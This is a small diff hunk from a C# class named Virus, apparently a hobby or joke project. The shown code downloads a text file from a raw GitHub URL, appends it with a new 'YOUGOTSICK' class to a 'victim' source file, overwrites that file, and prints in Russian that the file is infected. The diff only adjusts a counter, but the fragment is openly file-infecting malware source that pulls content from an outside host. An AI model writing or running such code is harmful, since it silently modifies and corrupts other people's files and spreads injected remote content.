@@ -50,7 +50,7 @@ public class Virus
             wb.DownloadFile("https://raw.githubusercontent.com/nightie11/JokerJoke/refs/heads/main/joker.txt", "../../../../ConsoleApp1/virusText.txt");
         }
 
-        victim_inside += "\n\npublic class YOUGOTSICK" + (CanHaveImmunity.Count + 1).ToString() + "{";
+        victim_inside += "\n\npublic class YOUGOTSICK" + (CanHaveImmunity.Count).ToString() + "{";
         victim_inside += "\n" + File.ReadAllText("../../../../ConsoleApp1/virusText.txt");
         File.WriteAllText(victim, victim_inside);
         Console.WriteLine($"ФАЙЛ {victim} ЗАРАЖЁН");
